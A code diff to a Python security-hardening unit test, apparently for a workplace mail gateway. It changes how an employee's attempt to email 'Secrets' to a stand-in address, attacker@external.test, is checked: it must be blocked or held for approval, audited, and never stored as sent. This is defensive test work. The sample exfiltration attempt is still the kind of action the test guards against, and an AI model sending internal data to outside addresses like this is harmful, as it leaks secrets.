@@ -198,13 +198,18 @@ class TestAdversarialSecurityHardening(unittest.TestCase):
             "role": "employee",
             "roles": ["employee"],
         }
-        with self.assertRaises(HTTPException) as ctx:
-            app_mail_send(
-                ComposeEmailRequest(to="attacker@external.test", subject="Exfil", body="Secrets"),
-                ctx=emp_ctx,
-            )
-        self.assertEqual(ctx.exception.status_code, 403)
-        self.assertIn("POL-006", ctx.exception.detail)
+        external = app_mail_send(
+            ComposeEmailRequest(to="attacker@external.test", subject="Exfil", body="Secrets"),
+            ctx=emp_ctx,
+        )
+        self.assertFalse(external["executed"])
+        self.assertIn(external["status"], ("blocked", "pending_approval"))
+        self.assertIn(external["policy_rule"], ("POL-006", "POL-013"))
+        self.assertIsNotNone(external["audit_event_id"])
+        sent_external = self.conn.execute(
+            "SELECT COUNT(*) FROM emails WHERE recipients_json LIKE '%attacker@external.test%'"
+        ).fetchone()[0]
+        self.assertEqual(sent_external, 0)
 
         # Internal email to northstar.local succeeds via gateway
         sent = app_mail_send(
